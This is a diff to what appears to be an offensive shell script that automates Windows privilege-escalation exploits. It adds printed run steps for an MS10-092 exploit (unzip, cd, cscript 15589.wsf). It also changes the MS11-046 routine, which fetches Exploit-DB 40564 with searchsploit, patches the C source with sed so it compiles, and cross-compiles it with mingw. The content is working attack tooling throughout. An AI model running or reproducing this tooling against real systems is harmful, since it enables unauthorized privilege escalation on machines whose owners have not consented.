@@ -671,6 +671,9 @@ perform_ms10_092() {
     fi
     zip -r $cve_dir.zip $cve_dir
     generate_windows_download "$cve_dir.zip"
+    echo 'unzip MS10-092/exploit.zip;'
+    echo 'cd MS10-092;'
+    echo 'cscript 15589.wsf;'
 
 }   
 
@@ -686,7 +689,10 @@ perform_ms11_046() {
     if [[ ! -f 40564.c ]]; then
         searchsploit -m 40564
     fi
-    i686-w64-mingw32-gcc 40564.c -o $exploit_name -lws2_32
+    cp "40564.c" "temp.c"
+    sed -E -i 's/FARPROC ZwQuerySystemInformation/typedef NTSTATUS (WINAPI *PZWQUERYSYSTEMINFORMATION)(UINT, PVOID, ULONG, PULONG);/g' temp.c
+    sed -E -i 's/ZwQuerySystemInformation = (.*)/PZWQUERYSYSTEMINFORMATION ZwQuerySystemInformation = (PZWQUERYSYSTEMINFORMATION)\1/g' temp.c
+    i686-w64-mingw32-gcc temp.c -o $exploit_name -lws2_32
     popd || return 1
     if [[ -f "$cve_dir.zip" ]]; then
         rm "$cve_dir.zip"
